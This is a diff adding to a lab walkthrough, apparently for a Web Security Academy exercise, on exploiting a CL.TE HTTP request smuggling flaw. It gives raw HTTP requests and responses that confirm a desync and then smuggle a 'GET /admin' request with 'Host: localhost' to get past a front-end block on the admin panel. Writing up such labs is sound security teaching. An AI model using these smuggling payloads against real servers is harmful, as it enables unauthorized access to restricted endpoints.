@@ -1,6 +1,6 @@
-<h1>How To Exploit HTTP Request Smuggling Vulnerabilities - FOR EDUCATIONAL PURPOSES ONLY</h1>
+<h1>FOR EDUCATIONAL PURPOSES ONLY</h1>
 
-<h3>Exploiting HTTP request smuggling to bypass front-end security controls, CL.TE vulnerability</h3>
+<h1>Exploiting HTTP request smuggling to bypass front-end security controls, CL.TE vulnerability</h1>
 
 The lab environment involves a front-end and back-end server, and the front-end server doesn't support chunked encoding. There's an admin panel at /admin, but the front-end server blocks access to it.
 
@@ -91,7 +91,122 @@ X
 
 2. Use Differential Responses To Verify Infastructure
 
-[TO BE CONTINUED]
+[CL.TE]
+
+**Identify A Baseline Response For A Normal Request**
+
+[REQUEST]
+
+```
+POST / HTTP/1.1
+Host: 0a8800bc0329818782d46fb3008800bd.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 7
+
+foo=bar
+```
+
+[RESPONSE]
+
+```
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Set-Cookie: session=xxbMYMogPK8P3ogaQPEElhcY69QTCj4S; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 8656
+```
+
+**Cause A Parser Dissagreement - CL.TE**
+
+[REQUEST]
+
+```
+POST / HTTP/1.1
+Host: 0a8800bc0329818782d46fb3008800bd.web-security-academy.net
+Transfer-Encoding: chunked
+Content-Length: 62
+Content-Type: application/x-www-form-urlencoded
+
+0
+
+GET /fakepathnotreal6942031337.txt HTTP/1.1
+X-Ignored: X
+```
+
+[RESPONSE]
+
+```
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Set-Cookie: session=Exxka610BRcr6H3NuOwklB2quc7o5NBU; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 8656
+```
+
+**Resend The Normal Request And Notice You Get A 404 This Time - We Successfully Caused a Desynchronization**
+
+[REQUEST]
+
+```
+POST / HTTP/1.1
+Host: 0a8800bc0329818782d46fb3008800bd.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 7
+
+foo=bar
+```
+
+[RESPONSE]
+
+```
+HTTP/1.1 404 Not Found
+Content-Type: application/json; charset=utf-8
+Set-Cookie: session=tQqRgf7rlm5ZMyZ8IARwOJnZCC7OuWzh; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 11
+
+"Not Found"
+```
+
+
+3. Cause an HTTP Desync that makes a request to the restricted /admin
+
+**Proving /admin Is Restricted**
+
+<img width="1409" height="633" alt="image" src="https://github.com/user-attachments/assets/3a972251-7436-4a42-928a-dae4a06a8776" />
+
+
+**Creating A Parser Dissagreement That Causes A Desync And Requests /admin Endpoint**
+
+[REQUEST]
+
+```
+POST / HTTP/1.1
+Host: 0a8800bc0329818782d46fb3008800bd.web-security-academy.net
+Transfer-Encoding: chunked
+Content-Length: 115
+Content-Type: application/x-www-form-urlencoded
+
+0
+
+GET /admin HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 10
+
+x=
+```
+
+[RESPONSE]
+
+
+**Resend The Baseline Request After Creating The Parser Dissagreement And Notice You Are Served The /admin Endpoint - Desync Successful**
+
+<img width="1415" height="683" alt="image" src="https://github.com/user-attachments/assets/ef9b31d3-8e8a-443e-8d4e-174c31023581" />
+
 
 
 
